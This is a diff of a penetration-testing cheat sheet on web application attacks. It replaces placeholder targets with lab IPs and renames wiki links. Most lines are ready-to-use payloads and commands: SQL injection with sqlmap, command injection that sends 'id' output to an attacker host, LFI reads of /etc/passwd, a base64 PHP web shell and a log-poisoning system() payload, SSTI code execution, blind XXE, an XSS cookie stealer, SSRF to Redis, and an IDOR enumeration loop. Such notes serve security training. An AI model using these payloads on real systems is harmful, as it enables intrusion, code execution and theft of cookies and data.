@@ -27,39 +27,39 @@ Web application testing requires a systematic approach to ensure no attack vecto
 ### Tech Stack & Directory Enumeration
 ```bash
 # Identify technologies and headers
-whatweb http://<target>
-curl -I http://<target>            
-curl http://<target>/robots.txt    # Disallowed paths = interesting paths
+whatweb http://172.16.5.25
+curl -I http://172.16.5.25            
+curl http://172.16.5.25/robots.txt    # Disallowed paths = interesting paths
 
 # Directory & File enumeration
-gobuster dir -u http://<target> -w /usr/share/seclists/Discovery/Web-Content/raft-large-directories.txt -x php,html,js,txt,bak,old,zip -o dirs.txt
-ffuf -u http://<target>/FUZZ -w /usr/share/seclists/Discovery/Web-Content/common.txt -mc 200,301,302 -o ffuf.txt
+gobuster dir -u http://172.16.5.25 -w /usr/share/seclists/Discovery/Web-Content/raft-large-directories.txt -x php,html,js,txt,bak,old,zip -o dirs.txt
+ffuf -u http://172.16.5.25/FUZZ -w /usr/share/seclists/Discovery/Web-Content/common.txt -mc 200,301,302 -o ffuf.txt
 
 # Virtual host enumeration
-gobuster vhost -u http://<target> -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt --append-domain
+gobuster vhost -u http://172.16.5.25 -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt --append-domain
 
 # JS file analysis (often contains API keys, endpoints, secrets)
-python3 linkfinder.py -i http://<target> -d -o results.html
+python3 linkfinder.py -i http://172.16.5.25 -d -o results.html
 ```
 
 ### CMS & API Discovery
 ```bash
 # WordPress
-wpscan --url http://<target> --enumerate u,p,t,vp,vt --api-token <TOKEN> -o wpscan.txt
+wpscan --url http://172.16.5.25 --enumerate u,p,t,vp,vt --api-token <TOKEN> -o wpscan.txt
 # Manual: /wp-login.php, /wp-admin/, /xmlrpc.php, /wp-content/uploads/
 
 # Joomla & Drupal
-joomscan -u http://<target> -ec
-droopescan scan drupal -u http://<target> -t 8
+joomscan -u http://172.16.5.25 -ec
+droopescan scan drupal -u http://172.16.5.25 -t 8
 # Manual: /administrator, /configuration.php, /CHANGELOG.txt, /node/1
 
 # Magento
-php magescan.phar scan:run http://<target>
+php magescan.phar scan:run http://172.16.5.25
 # Manual: /admin, /app/etc/local.xml, /app/etc/env.php
 
 # API & GraphQL Discovery
-ffuf -u http://<target>/api/v1/FUZZ -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt
-curl -X POST http://<target>/graphql -H "Content-Type: application/json" -d '{"query":"{ __schema { types { name } } }"}'
+ffuf -u http://172.16.5.25/api/v1/FUZZ -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt
+curl -X POST http://172.16.5.25/graphql -H "Content-Type: application/json" -d '{"query":"{ __schema { types { name } } }"}'
 ```
 
 ---
@@ -90,7 +90,7 @@ curl -X POST http://<target>/graphql -H "Content-Type: application/json" -d '{"q
 
 > [!EXAMPLE] Automated with sqlmap
 > ```bash
-> sqlmap -u "http://<target>/page.php?id=1" --dbs
+> sqlmap -u "http://172.16.5.25/page.php?id=1" --dbs
 > sqlmap -r request.txt --dbs --batch --random-agent --proxy=http://127.0.0.1:8080
 > ```
 > [!CHECK] Crucial sqlmap flags
@@ -102,9 +102,9 @@ curl -X POST http://<target>/graphql -H "Content-Type: application/json" -d '{"q
 # Operators: ; id | id || id && id `id` $(id)
 
 # Blind Command Injection (Out-of-Band)
-; ping -c 4 <ATTACKER-IP>    # Check tcpdump on attacker
+; ping -c 4 172.16.5.200    # Check tcpdump on attacker
 ; sleep 5                    # Time-based
-; curl http://<ATTACKER>/?c=$(id)   # Exfiltrate via HTTP
+; curl http://172.16.5.200/?c=$(id)   # Exfiltrate via HTTP
 
 # Filter bypasses
 ${IFS}id              # IFS as space
@@ -114,14 +114,14 @@ ${IFS}id              # IFS as space
 ### 📂 Local/Remote File Inclusion (LFI/RFI)
 ```http
 # Path Traversal & Encoding
-http://<target>/page.php?file=../../../../etc/passwd
-http://<target>/page.php?file=..%2F..%2F..%2Fetc%2Fpasswd
-http://<target>/page.php?file=../../etc/passwd%00  # Null byte (PHP < 5.3.4)
+http://172.16.5.25/page.php?file=../../../../etc/passwd
+http://172.16.5.25/page.php?file=..%2F..%2F..%2Fetc%2Fpasswd
+http://172.16.5.25/page.php?file=../../etc/passwd%00  # Null byte (PHP < 5.3.4)
 
 # PHP Wrappers
-http://<target>/page.php?file=php://filter/convert.base64-encode/resource=index.php
-http://<target>/page.php?file=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7Pz4=
-http://<target>/page.php?file=expect://id
+http://172.16.5.25/page.php?file=php://filter/convert.base64-encode/resource=index.php
+http://172.16.5.25/page.php?file=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7Pz4=
+http://172.16.5.25/page.php?file=expect://id
 ```
 > [!TIP] LFI to RCE Vectors
 > 1. **Log Poisoning:** Inject `<?php system($_GET['cmd']); ?>` into User-Agent, then include `/var/log/apache2/access.log`.
@@ -134,7 +134,7 @@ http://<target>/page.php?file=expect://id
 # Jinja2 (Python): {{7*7}} -> {{cycler.__init__.__globals__.os.popen('id').read()}}
 # Twig (PHP): {{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}
 # Freemarker (Java): <#assign ex="freemarker.template.utility.Execute"?new()>${ ex("id")}
-# Tool: tplmap -u "http://<target>/?name=*" --os-shell
+# Tool: tplmap -u "http://172.16.5.25/?name=*" --os-shell
 ```
 ```xml
 <!-- XXE Payloads -->
@@ -143,7 +143,7 @@ http://<target>/page.php?file=expect://id
 <root><data>&xxe;</data></root>
 
 <!-- Blind XXE (Out-of-Band via malicious.dtd) -->
-<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://<ATTACKER>/malicious.dtd"> %xxe;]>
+<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://172.16.5.200/malicious.dtd"> %xxe;]>
 ```
 
 ---
@@ -160,14 +160,14 @@ http://<target>/page.php?file=expect://id
 <script>alert`1`</script>           <!-- Backtick syntax -->
 
 <!-- Cookie Stealer -->
-<script>new Image().src='http://<ATTACKER>/steal?c='+document.cookie</script>
+<script>new Image().src='http://172.16.5.200/steal?c='+document.cookie</script>
 
 <!-- Polyglot XSS -->
 jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
 ```
 ```bash
 # CORS Misconfiguration Testing
-curl -H "Origin: https://attacker.com" -I http://<target>/api/data
+curl -H "Origin: https://attacker.com" -I http://172.16.5.25/api/data
 # Look for: Access-Control-Allow-Origin: https://attacker.com + Allow-Credentials: true
 # Bypasses: Origin: null | Origin: https://attacker-target.com | Origin: https://target.com.attacker.com
 ```
@@ -201,7 +201,7 @@ hashcat -m 16500 <JWT> rockyou.txt
 
 # Mass IDOR enumeration script
 for i in $(seq 1 500); do
-  curl -s -H "Cookie: session=<token>" "http://<target>/api/user/$i" | grep -v "Access Denied"
+  curl -s -H "Cookie: session=<token>" "http://172.16.5.25/api/user/$i" | grep -v "Access Denied"
 done
 ```
 
@@ -219,13 +219,13 @@ done
 ### 🌐 SSRF & WebSockets
 ```bash
 # SSRF: Probe internal network, AWS metadata (169.254.169.254)
-http://<target>/api/fetch?url=http://127.0.0.1/
-http://<target>/api/fetch?url=http://0.0.0.0/
-http://<target>/api/fetch?url=http://[::1]/
+http://172.16.5.25/api/fetch?url=http://127.0.0.1/
+http://172.16.5.25/api/fetch?url=http://0.0.0.0/
+http://172.16.5.25/api/fetch?url=http://[::1]/
 # Gopher to Redis: url=gopher://127.0.0.1:6379/_%2A1%0D%0A%248%0D%0Aflushall%0D%0A
 
 # WebSockets (wscat)
-wscat -c ws://<target>/ws
+wscat -c ws://172.16.5.25/ws
 # Test for Cross-Site WebSocket Hijacking (CSWSH) if no CSRF token on handshake
 ```
 
@@ -282,10 +282,10 @@ Web App Testing Flow
 ---
 
 ## 🔗 Related Topics
-- [[Initial Enumeration & Scanning]]
-- [[Service Enumeration & Exploitation]]
-- [[Active Directory Enumeration]]
-- [[Pivoting and Tunneling]]
+- [[🔄 Enum_flow]]
+- [[🛠️ 03_Service_Enumeration]]
+- [[🔭 AD-General-Enumeration]]
+- [[🔄 00_PIVOT_WORKFLOW]]
 
 ---
 
@@ -295,4 +295,3 @@ Web App Testing Flow
 - [ ] Bypass a file upload filter using Magic Bytes and an `.htaccess` configuration file.
 - [ ] Crack a weak JWT secret using `hashcat` and forge an admin token.
 - [ ] Exploit an IDOR vulnerability by writing a bash loop to enumerate and download 500 hidden invoices.
-```
